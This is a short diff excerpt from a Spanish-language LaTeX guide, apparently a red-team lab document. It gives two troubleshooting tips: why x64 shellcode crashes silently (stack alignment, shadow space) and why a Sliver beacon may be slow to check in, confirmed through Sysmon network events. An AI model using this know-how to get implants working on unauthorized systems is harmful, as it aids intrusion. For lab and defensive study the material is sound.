+    \item \textbf{El \textit{shellcode} revienta de forma silenciosa al ejecutarse.} Casi siempre es la ABI de x64: pila desalineada (\texttt{RSP mod 16 = 0} antes de cada \texttt{call}) o \textit{shadow space} de 32 bytes no reservado. El \textit{debugger} apuntará a un \textit{crash} dentro de una API de Windows, no en el propio \textit{shellcode}.
+
+    \item \textbf{El \textit{beacon} no aparece de inmediato en Sliver.} El \textit{check-in} respeta el intervalo de \textit{beaconing} configurado en el \texttt{generate}: esperar al menos un ciclo completo antes de diagnosticar un fallo. La presencia de conexiones periódicas en Sysmon EID~3 confirma que el implante está vivo aunque la consola no lo muestre todavía.
+\end{itemize}
